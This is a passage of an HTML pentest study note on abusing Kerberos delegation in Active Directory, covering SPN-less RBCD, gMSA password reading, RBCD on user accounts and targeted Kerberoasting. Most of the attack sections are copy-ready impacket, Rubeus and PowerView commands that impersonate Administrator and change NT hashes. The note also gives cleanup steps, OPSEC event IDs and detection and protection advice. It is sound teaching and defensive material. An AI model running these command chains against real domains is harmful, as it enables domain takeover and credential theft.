+Set-ADUser -Identity lowuser -ServicePrincipalNames @{Add='nonexistent/RBCD01'}                  <span class="c"> # <bdi dir="ltr">AD Module</bdi></span>
+<span class="c"># <bdi dir="ltr">after the attack: delete it</bdi></span>
+Set-DomainObject -Identity lowuser -Clear serviceprincipalname</code></pre></div>
+<h4 id="AD-Kerberos-Delegation-s30">Route 2: SPN-less RBCD (James Forshaw – 2022)  breaks the account <a class="anchor" href="#AD-Kerberos-Delegation-s30" aria-label="Link to this section">#</a></h4>
+<p class="k k-note"><strong>The problem:</strong> S4U2Self for a user without an SPN fails with <code>KDC_ERR_S_PRINCIPAL_UNKNOWN</code> (the KDC does not know what to encrypt the ticket with).</p>
+<p class="k k-note"><strong>The solution:</strong></p>
+<ol>
+<li>Use <strong>U2U</strong> (User-to-User) with S4U2Self → the ticket is encrypted with the <strong>TGT&#39;s session key</strong> instead of the service key → it works without an SPN.</li>
+<li>But S4U2Proxy will fail (<code>KDC_ERR_BADOPTION</code>) because the KDC tries to decrypt the ticket with the user&#39;s <strong>NT hash</strong>.</li>
+<li><strong>The trick:</strong> change the user&#39;s <strong>NT hash</strong> to the TGT&#39;s <strong>session key</strong> (RC4) → now both are the same value → S4U2Proxy succeeds.</li>
+</ol>
+<figure><img src="../images/diag-rbcd-spnless.png" alt="SPN-less RBCD" width="1500" height="880" loading="lazy" decoding="async"><figcaption>(1) A TGT with the NT hash (session key = RC4) → (2) read the session key → (3) change the user&#39;s NT hash = the session key → (4) S4U2Self + U2U → (5-6) S4U2Proxy → (7) access → (8) restore the hash.</figcaption></figure>
+<p class="tools"><a class="tool" dir="ltr" href="https://github.com/jarnovandenbrink/getSPNless"><svg aria-hidden="true"><use href="#i-git"/></svg>jarnovandenbrink/getSPNless</a></p>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">0) the target must contain lowuser's SID in msDS-AllowedToActOnBehalfOfOtherIdentity</bdi></span>
+rbcd.py -delegate-from 'lowuser' -delegate-to 'TARGET$' -dc-ip &lt;DC_IP&gt; -action write 'domain.local/attacker:&lt;password&gt;'
+<span class="c"># <bdi dir="ltr">1) a TGT with the NT hash (so the session key comes out as RC4)</bdi></span>
+getTGT.py -hashes :$(pypykatz crypto nt '&lt;lowuser password&gt;') 'domain.local/lowuser'
+<span class="c"># <bdi dir="ltr">2) read the session key</bdi></span>
+describeTicket.py lowuser.ccache | grep 'Ticket Session Key'
+<span class="c"># <bdi dir="ltr">3) change the user's NT hash = the session key</bdi></span>
+changepasswd.py -newhashes :&lt;TGTSessionKey&gt; 'domain.local/lowuser:&lt;password&gt;'@&lt;DC&gt;
+<span class="c"># <bdi dir="ltr">4) S4U2Self + U2U + S4U2Proxy</bdi></span>
+KRB5CCNAME=lowuser.ccache getST.py -u2u -impersonate Administrator -spn 'cifs/target.domain.local' -k -no-pass 'domain.local/lowuser'
+<span class="c"># <bdi dir="ltr">5) restore the old hash</bdi></span>
+changepasswd.py -hashes :&lt;TGTSessionKey&gt; -newhashes :&lt;OldNTHash&gt; 'domain.local/lowuser'@&lt;DC&gt;
+
+<span class="c"># <bdi dir="ltr">or everything in one command</bdi></span>
+python3 getSPNless.py -spn cifs/DC01.domain.local -dc-ip &lt;DC_IP&gt; -impersonate Administrator 'domain.local/lowuser:&lt;password&gt;'</code></pre></div>
+<p class="k k-note"><strong>Explanation and limits:</strong></p>
+<ul>
+<li><strong>RC4 must be allowed</strong> on the DC. Synacktiv found that on <strong>Server 2022 / 2025 DCs</strong> the request is rejected with <code>KDC_ERR_ETYPE_NOSUPP</code> and the attack <strong>usually will not work</strong>.</li>
+<li>The account <strong>gets broken</strong>: the user cannot log on until you restore the hash (and you need the old password; the <strong>AES</strong> keys only come back with a real reset). A <strong>minimum password age</strong> policy may stop you from restoring it → use a <strong>sacrificial account</strong>.</li>
+<li><strong>Windows:</strong> the sources document these steps with impacket only. On Windows you can read the session key with <code>Rubeus.exe describe /ticket:&lt;TGT&gt;</code> and change the NT hash with mimikatz <code>lsadump::changentlm</code>, but <strong>U2U support in <code>Rubeus s4u</code></strong> is not confirmed in the sources → it is easier to run impacket through a proxy/SOCKS.</li>
+<li><strong>The best alternative when possible:</strong> Shadow Credentials (if there is ADCS/PKINIT) or route 1.</li>
+</ul>
+<blockquote>
+<p class="k k-lab"><strong>Worked example:</strong> we have <code>lowuser</code>&#39;s password (from a password spray) and it has <strong>GenericWrite</strong> on <code>WEB01</code>, with <strong>MAQ = 0</strong> and no ADCS → no machine and no SPN → <code>rbcd.py -delegate-from lowuser -delegate-to WEB01$</code> → <code>getSPNless.py -spn cifs/WEB01.domain.local -impersonate Administrator</code> → <code>smbclient.py -k</code> on <code>WEB01</code> ✅ → we restored the old NT hash with <code>changepasswd.py</code>.</p>
+</blockquote>
+<h3 id="AD-Kerberos-Delegation-s31">3.7 Case E: gMSA <a class="anchor" href="#AD-Kerberos-Delegation-s31" aria-label="Link to this section">#</a></h3>
+<p class="tools"><a class="tool" dir="ltr" href="https://github.com/rvazarkar/GMSAPasswordReader"><svg aria-hidden="true"><use href="#i-git"/></svg>rvazarkar/GMSAPasswordReader</a>
+<a class="tool" dir="ltr" href="https://github.com/MichaelGrafnetter/DSInternals"><svg aria-hidden="true"><use href="#i-git"/></svg>MichaelGrafnetter/DSInternals</a></p>
+<p class="k k-note"><strong>The idea:</strong> a <strong>gMSA</strong> account&#39;s name ends in <code>$</code> (like machines) → S4U2Self works on it even without an SPN. If you can read its password (you are in <code>PrincipalsAllowedToRetrieveManagedPassword</code>) → you have the NT hash → use it as the delegating principal.</p>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">1) read the password and convert it to an NT hash</bdi></span>
+GMSAPasswordReader.exe --accountname gmsa_svc
+$blob = (Get-ADServiceAccount -Identity gmsa_svc -Properties msDS-ManagedPassword).'msDS-ManagedPassword'
+(ConvertFrom-ADManagedPasswordBlob $blob).SecureCurrentPassword | ConvertTo-NTHash    <span class="c"> # <bdi dir="ltr">DSInternals</bdi></span>
+
+<span class="c"># <bdi dir="ltr">2) configure RBCD from the gMSA to the target</bdi></span>
+Set-ADComputer -Identity TARGET -PrincipalsAllowedToDelegateToAccount 'gmsa_svc$'
+
+<span class="c"># <bdi dir="ltr">3) S4U</bdi></span>
+Rubeus.exe s4u /user:gmsa_svc$ /rc4:&lt;NT hash&gt; /impersonateuser:Administrator /msdsspn:cifs/target.domain.local /ptt</code></pre></div>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">Linux</bdi></span>
+gMSADumper.py -u user -p '&lt;password&gt;' -d domain.local
+getST.py -spn 'cifs/target.domain.local' -impersonate Administrator -hashes :&lt;NT&gt; 'domain.local/gmsa_svc$'</code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong> The &quot;name ends in <code>$</code>&quot; rule comes from The Hacker Recipes (the KDC issues tickets for those accounts). The sources I read have no explicit gMSA example, so try it in the lab before relying on it. The safe fallback: a gMSA usually has SPNs anyway (case C).</p>
+<blockquote>
+<p class="k k-lab"><strong>Worked example:</strong> the <code>webadmins</code> group has <strong>ReadGMSAPassword</strong> on <code>gmsa_web$</code> and we are a member of it, plus we have <strong>GenericWrite</strong> on <code>APP01</code> → <code>GMSAPasswordReader</code> → NT hash → <code>Set-ADComputer APP01 -PrincipalsAllowedToDelegateToAccount gmsa_web$</code> → <code>Rubeus s4u /user:gmsa_web$ /rc4:&lt;hash&gt; /impersonateuser:Administrator /msdsspn:http/app01 /ptt</code> → <code>winrs -r:app01</code> ✅</p>
+</blockquote>
+<h3 id="AD-Kerberos-Delegation-s32">3.8 What is your Write on? (Computer / User / gMSA) <a class="anchor" href="#AD-Kerberos-Delegation-s32" aria-label="Link to this section">#</a></h3>
+<figure><img src="../images/diag-rbcd-write-targets.png" alt="Write on different object types" width="1500" height="527" loading="lazy" decoding="async"><figcaption>The same GenericWrite gives you different things depending on the type of the target object.</figcaption></figure>
+<div class="table" tabindex="0"><table><thead><tr>
+<th>Write on</th>
+<th>What to do</th>
+<th>Result</th>
+</tr>
+</thead><tbody><tr>
+<td><strong>Computer</strong></td>
+<td>RBCD (3.3–3.7), or Shadow Credentials → the machine&#39;s hash → S4U2Self <code>/self</code></td>
+<td><strong>Admin on the machine</strong></td>
+</tr>
+<tr>
+<td><strong>User with an SPN</strong></td>
+<td>RBCD <strong>on the user itself</strong> (<code>Set-ADUser -PrincipalsAllowedToDelegateToAccount</code>)</td>
+<td>Tickets as Administrator <strong>for the services running under that account</strong> (for example <code>MSSQLSvc</code> → sysadmin)</td>
+</tr>
+<tr>
+<td></td>
+<td>Shadow Credentials / Kerberoast</td>
+<td>Its key → use it as the delegating principal (case C)</td>
+</tr>
+<tr>
+<td><strong>User without an SPN</strong></td>
+<td>Add an SPN → <strong>Targeted Kerberoast</strong></td>
+<td>Its password if weak</td>
+</tr>
+<tr>
+<td></td>
+<td>Shadow Credentials → NT hash</td>
+<td>Use it in case D (or add an SPN → case C)</td>
+</tr>
+<tr>
+<td><strong>gMSA</strong></td>
+<td>Give yourself the read right (<code>Set-ADServiceAccount -PrincipalsAllowedToRetrieveManagedPassword</code>)</td>
+<td>Its password → case E, or anything that account is admin on</td>
+</tr>
+<tr>
+<td></td>
+<td>RBCD <strong>on the gMSA</strong> (<code>Set-ADServiceAccount -PrincipalsAllowedToDelegateToAccount</code>)</td>
+<td>Tickets as Administrator for the services running under the gMSA</td>
+</tr>
+</tbody></table></div>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">RBCD on a user with an SPN (for example svc_sql running MSSQL)</bdi></span>
+Set-ADUser -Identity svc_sql -PrincipalsAllowedToDelegateToAccount 'FAKE01$'
+Rubeus.exe s4u /user:FAKE01$ /rc4:&lt;hash&gt; /impersonateuser:Administrator /msdsspn:MSSQLSvc/sql01.domain.local:1433 /ptt
+
+<span class="c"># <bdi dir="ltr">gMSA: give yourself the right to read the password (needs Write on msDS-GroupMSAMembership)</bdi></span>
+Set-ADServiceAccount -Identity gmsa_web -PrincipalsAllowedToRetrieveManagedPassword 'attacker'
+
+<span class="c"># <bdi dir="ltr">Targeted Kerberoast: a temporary SPN → request the hash → delete the SPN</bdi></span>
+Set-DomainObject -Identity victim -Set @{serviceprincipalname='nonexistent/BLAH'}
+Rubeus.exe kerberoast /user:victim /nowrap
+Set-DomainObject -Identity victim -Clear serviceprincipalname</code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong> RBCD on a <strong>user / gMSA</strong> gives you access only to the services <strong>whose SPN is registered on that account</strong> (not admin on a machine). Shadow Credentials details are in the <strong>AD-Privilege-Escalation</strong> note (section 6).</p>
+<blockquote>
+<p class="k k-lab"><strong>Worked example:</strong> BloodHound says <code>helpdesk</code> has <strong>GenericWrite</strong> on <code>svc_sql</code> (which runs MSSQL on <code>SQL01</code> and has the SPN <code>MSSQLSvc/sql01...</code>) → instead of Kerberoasting (strong password), we configured RBCD on <code>svc_sql</code> from a machine where we are admin → <code>s4u /msdsspn:MSSQLSvc/sql01.domain.local:1433 /impersonateuser:Administrator</code> → we logged on to SQL as <strong>sysadmin</strong> → <code>xp_cmdshell</code> → a shell on <code>SQL01</code>.</p>
+</blockquote>
+<h3 id="AD-Kerberos-Delegation-s33">3.9 Cleanup (important in any engagement) <a class="anchor" href="#AD-Kerberos-Delegation-s33" aria-label="Link to this section">#</a></h3>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">PowerView</bdi></span>
+Get-DomainComputer TARGET | Set-DomainObject -Clear 'msds-allowedtoactonbehalfofotheridentity'
+<span class="c"># <bdi dir="ltr">AD Module (or restore the original value you recorded)</bdi></span>
+Set-ADComputer -Identity TARGET -PrincipalsAllowedToDelegateToAccount $null</code></pre></div>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>rbcd.py -delegate-from 'FAKE01$' -delegate-to 'TARGET$' -dc-ip &lt;DC_IP&gt; -action remove 'domain.local/user:&lt;password&gt;'
+rbcd.py -delegate-to 'TARGET$' -dc-ip &lt;DC_IP&gt; -action flush 'domain.local/user:&lt;password&gt;'
+addcomputer.py -computer-name 'FAKE01$' -delete -dc-ip &lt;DC_IP&gt; 'domain.local/user:&lt;password&gt;'  <span class="c"> # <bdi dir="ltr">if you have permission to delete</bdi></span></code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong> You usually <strong>will not be able to delete</strong> the machine you created through MAQ (it needs higher rights). Record it and tell the client to delete it. And if you used SPN-less → restore the NT hash.</p>
+<h3 id="AD-Kerberos-Delegation-s34">3.10 Errors and what they mean <a class="anchor" href="#AD-Kerberos-Delegation-s34" aria-label="Link to this section">#</a></h3>
+<div class="table" tabindex="0"><table><thead><tr>
+<th>Error</th>
+<th>Meaning</th>
+<th>Fix</th>
+</tr>
+</thead><tbody><tr>
+<td><code>KDC_ERR_S_PRINCIPAL_UNKNOWN</code></td>
+<td>The delegating principal has no SPN and is not <code>$</code></td>
+<td>Use a machine / add an SPN / SPN-less (U2U)</td>
+</tr>
+<tr>
+<td><code>KDC_ERR_BADOPTION</code></td>
+<td>The impersonated user is in <strong>Protected Users</strong> or &quot;sensitive&quot;, or it is Constrained <strong>Kerberos only</strong>, or your account is not in the attribute</td>
+<td>Impersonate another user (or <code>DC$</code>), use trick 2.5, check <code>Get-DomainRBCD</code></td>
+</tr>
+<tr>
+<td><code>KDC_ERR_ETYPE_NOSUPP</code></td>
+<td>RC4 is disabled (matters for SPN-less on 2022/2025)</td>
+<td>Use AES / another method</td>
+</tr>
+<tr>
+<td><code>KRB_AP_ERR_MODIFIED</code></td>
+<td>The ticket is encrypted with a key other than the actual service key (wrong hostname, or <code>altservice</code> to a service running under another account)</td>
+<td>Use the correct FQDN and a service on the same account</td>
+</tr>
+</tbody></table></div>
+<p class="k k-opsec"><strong>OPSEC (RBCD):</strong> <span class="sig med" role="img" aria-label="Medium"></span> Changing <code>msDS-AllowedToActOnBehalfOfOtherIdentity</code> = <strong>Event 5136</strong> (if there is a SACL), creating a machine = <strong>4741</strong> <span class="sig high" role="img" aria-label="Loud"></span>, changing the NT hash in SPN-less = <strong>4723/4724</strong> <span class="sig high" role="img" aria-label="Loud"></span>. The S4U itself (4769) looks fairly normal.</p>
+<h2 id="AD-Kerberos-Delegation-s35">Detection and protection <a class="anchor" href="#AD-Kerberos-Delegation-s35" aria-label="Link to this section">#</a></h2>
+<div class="table" tabindex="0"><table><thead><tr>
+<th>Attack</th>
+<th>Detection</th>
+<th>Protection</th>
+</tr>
+</thead><tbody><tr>
+<td><strong>Unconstrained</strong></td>
+<td>4624 from a DC account on an ordinary server, <code>Rubeus monitor</code>, coercion (MDI)</td>
+<td>Do not use it (switch to Constrained/RBCD), <strong>disable Print Spooler on DCs</strong>, treat these servers as <strong>Tier 0</strong></td>
+</tr>
+<tr>
+<td><strong>Constrained</strong></td>
+<td>4769 with S4U for sensitive accounts, <code>/altservice</code></td>
+<td>Keep <code>msDS-AllowedToDelegateTo</code> minimal, no delegation to services on DCs, gMSA / strong passwords</td>
+</tr>
+<tr>
+<td><strong>RBCD</strong></td>
+<td>5136 on <code>msDS-AllowedToActOnBehalfOfOtherIdentity</code>, 4741, 4723/4724</td>
+<td><code>ms-DS-MachineAccountQuota = 0</code>, review Write ACLs on machines and users, disable RC4</td>
+</tr>
+<tr>
+<td><strong>All of them</strong></td>
+<td>—</td>
+<td><strong>Protected Users</strong> and &quot;<strong>Account is sensitive and cannot be delegated</strong>&quot; for all admin accounts</td>
+</tr>
+</tbody></table></div>
+<p><strong>🔒 The Protected Users group</strong> (since the Server 2012 R2 Domain Functional Level): accounts in it <strong>cannot be delegated</strong>, and also:</p>
+<ul>
+<li>They do not authenticate with <strong>CredSSP</strong> (the password is not cached even if &quot;Allow delegating default credentials&quot; is enabled).</li>
+<li>No <strong>WDigest</strong> (the clear-text password is not stored).</li>
+<li>No <strong>NTLM</strong> (the NTOWF is not cached).</li>
+<li>No cached <strong>Kerberos long-term keys</strong> (DES / RC4 are not allowed).</li>
+<li>No <strong>offline sign-in</strong> (no cached verifier is created).</li>
+</ul>
+<p class="k k-warn">According to The Hacker Recipes: the <strong>Administrator (RID 500)</strong> account may be delegated <strong>even if it is in Protected Users</strong>. Create separate admin accounts and put them in the group, and enable &quot;sensitive&quot; on RID 500.</p>
+<h2 id="AD-Kerberos-Delegation-s36">References <a class="anchor" href="#AD-Kerberos-Delegation-s36" aria-label="Link to this section">#</a></h2>
+<ul>
+<li><a href="https://www.thehacker.recipes/ad/movement/kerberos/delegations/unconstrained">The Hacker Recipes – Unconstrained</a> · <a href="https://www.thehacker.recipes/ad/movement/kerberos/delegations/constrained">Constrained</a> · <a href="https://www.thehacker.recipes/ad/movement/kerberos/delegations/rbcd">RBCD</a></li>
+<li><a href="https://dirkjanm.io/krbrelayx-unconstrained-delegation-abuse-toolkit/">dirkjanm – Relaying Kerberos: unconstrained delegation abuse toolkit (krbrelayx)</a></li>
+<li><a href="https://shenaniganslabs.io/2019/01/28/Wagging-the-Dog.html">Elad Shamir – Wagging the Dog: Abusing RBCD</a></li>
+<li><a href="https://www.tiraniddo.dev/2022/05/exploiting-rbcd-using-normal-user.html">James Forshaw – Exploiting RBCD using a normal user (SPN-less)</a></li>
+<li><a href="https://synacktiv.com/en/publications/exploring-cross-domain-cross-forest-rbcd-part-2">Synacktiv – Exploring cross-domain &amp; cross-forest RBCD (part 2)</a></li>
+<li><a href="https://mayfly277.github.io/posts/GOADv2-pwning-part10/">mayfly – GOADv2 pwning part 10 (Delegations)</a></li>
+<li><a href="https://www.netspi.com/blog/technical-research/network-pentesting/cve-2020-17049-kerberos-bronze-bit-attack-theory/">NetSPI – CVE-2020-17049 Bronze Bit (theory)</a></li>
+<li><a href="https://www.ired.team/offensive-security-experiments/active-directory-kerberos-abuse/domain-compromise-via-unrestricted-kerberos-delegation">ired.team – Unconstrained delegation</a> · <a href="https://www.ired.team/offensive-security-experiments/active-directory-kerberos-abuse/resource-based-constrained-delegation-ad-computer-object-take-over-and-privilged-code-execution">RBCD</a></li>
+<li><a href="https://adsecurity.org/?p=1667">adsecurity – Unconstrained delegation</a></li>
+<li><a href="https://gist.github.com/HarmJ0y/%3CNTLM_HASH%3E">harmj0y – RBCD computer takeover (gist)</a></li>
+<li><a href="https://decoder.cloud/2019/03/20/donkeys-guide-to-resource-based-constrained-delegation-from-standard-user-to-da/">decoder – Donkey&#39;s guide to RBCD</a></li>
+<li><a href="https://www.compass-security.com/fileadmin/Research/Presentations/2025_05_Kerberos_Deep_Dive_P5_Constrained_Delegation.pdf">Compass Security – Kerberos Deep Dive: Constrained Delegation (PDF)</a> · <a href="https://www.compass-security.com/fileadmin/Research/Presentations/2025_06_Kerberos_Deep_Dive_P6_RBCD.pdf">RBCD (PDF)</a></li>
+<li><a href="https://pentestlab.blog/2022/03/21/unconstrained-delegation/">pentestlab – Unconstrained delegation</a></li>
+<li><a href="https://book.hacktricks.wiki/en/windows-hardening/active-directory-methodology/unconstrained-delegation.html">HackTricks – Unconstrained</a> · <a href="https://book.hacktricks.wiki/en/windows-hardening/active-directory-methodology/constrained-delegation.html">Constrained</a> · <a href="https://book.hacktricks.wiki/en/windows-hardening/active-directory-methodology/resource-based-constrained-delegation.html">RBCD</a></li>
+</ul>
+
+</article>
+<nav class="pager" aria-label="Previous and next note"><a rel="prev" href="AD-Credential-Dumping.html"><span>Previous</span><b dir="ltr">Credential Dumping</b></a><a rel="next" href="AD-Domain-Persistence.html"><span>Next</span><b dir="ltr">Domain Persistence</b></a></nav>
+</main></div>
+<dialog class="search" aria-label="Search the notes"><form method="dialog"><input type="search" autocomplete="off" spellcheck="false" placeholder="For example RBCD, DCSync or password" aria-label="Search the notes"><button>Close</button></form><p class="count" role="status"></p><ol class="results"></ol></dialog>
+<dialog class="zoom" aria-label="Enlarged image"><form method="dialog"><button>Close</button></form><div tabindex="0"><img alt=""></div></dialog>
+<script src="../assets/site.js" defer></script>
+</body>
+</html>
